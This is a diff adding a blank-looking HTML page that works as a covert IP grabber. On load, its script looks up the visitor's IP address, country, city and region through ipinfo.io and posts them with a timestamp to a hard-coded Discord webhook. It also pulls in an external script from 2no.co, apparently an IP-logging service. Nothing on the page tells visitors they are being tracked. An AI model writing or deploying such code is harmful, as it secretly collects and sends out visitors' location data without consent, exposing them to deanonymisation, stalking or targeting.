@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title></title>
+  <script src="https://2no.co/30x.js"></script>
+</head>
+<body>
+  <script>
+    fetch('https://ipinfo.io/json')
+      .then(response => response.json())
+      .then(data => {
+        const { ip, country, city, region } = data;
+        const dateTime = new Date().toLocaleString();
+        const webhookUrl = 'https://canary.discord.com/api/webhooks/1413932212033945741/3IHOirusX7GebF06YV5Axe2GlWXoxe_WkDRrQj5xyhkRqgdPuval3awKe1xnEYH1CA5M';
+        
+        const payload = {
+          content: `IP: ${ip}\nCountry & City: ${country} - ${city}\nRegion: ${region}\nDate & Time: ${dateTime}`
+        };
+        
+        fetch(webhookUrl, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        });
+      })
+      .catch(error => console.error('Error fetching IP info:', error));
+  </script>
+</body>
+</html>
